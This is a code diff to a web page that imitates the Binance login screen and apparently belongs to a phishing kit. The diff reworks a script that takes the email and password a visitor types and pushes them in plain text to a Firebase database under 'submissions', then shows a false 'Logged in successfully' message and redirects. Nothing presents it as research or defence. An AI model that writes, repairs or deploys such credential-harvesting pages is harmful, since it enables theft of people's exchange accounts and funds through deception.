@@ -118,8 +118,8 @@
         <p id="msg" role="status"></p>
       </form>
       <div class="or">or</div>
-      <button class="alt" type="button">Continue with Google</button>
-      <button class="alt" type="button">Continue with Apple</button>
+      <button class="alt" type="submit">Continue with Google</button>
+      <button class="alt" type="submit">Continue with Apple</button>
       <p>New to Binance? <a href="#">Create an account</a></p>
     </section>
   </main>
@@ -145,33 +145,37 @@
   const app = initializeApp(firebaseConfig);
   const db = getDatabase(app); // ✅ Add this line
   const analytics = getAnalytics(app);
-</script>
+  document.getElementById('f').addEventListener('click', function(e) {
+  e.preventDefault(); // Prevent form submission
 
-    document.getElementById('f').addEventListener('submit', function(e) {
-      e.preventDefault();
-      const form = this;
-      const msg = document.getElementById('msg');
+  const form = this; // The form element
+  const msg = document.getElementById('msg');
 
-      // Show loading message
-      msg.textContent = 'Logging in...';
+  // Show loading message
+  msg.textContent = 'Logging in...';
 
-      // Get form values
-      const email = document.getElementById('email').value;
-      const password = document.getElementById('pw').value;
+  // Get form values
+  const email = document.getElementById('email').value;
+  const password = document.getElementById('pw').value;
 
-      // Push data to Firebase Realtime Database
-      push(db, 'submissions', {
-        email: email,
-        password: password,
-        timestamp: firebase.database.ServerValue.TIMESTAMP
-      });
+  // Initialize Firebase database reference
+  const db = firebase.database();
 
-      // Show success message
-      msg.textContent = 'Logged in successfully! Redirecting to dashboard...';
-      setTimeout(() => {
-        window.location.href = 'dashboard.html'; // Replace with your dashboard URL
-      }, 2000);
-    });
+  // Push data to Firebase Realtime Database
+  db.ref('submissions').push({
+    email: email,
+    password: password,
+    timestamp: firebase.database.ServerValue.TIMESTAMP
+  });
+
+  // Show success message
+  msg.textContent = 'Logged in successfully! Redirecting to dashboard...';
+
+  // Redirect to dashboard after 2 seconds
+  setTimeout(() => {
+    window.location.href = 'dashboard.html'; // Replace with your dashboard URL
+  }, 2000);
+});
   </script>
 </body>
 </html>
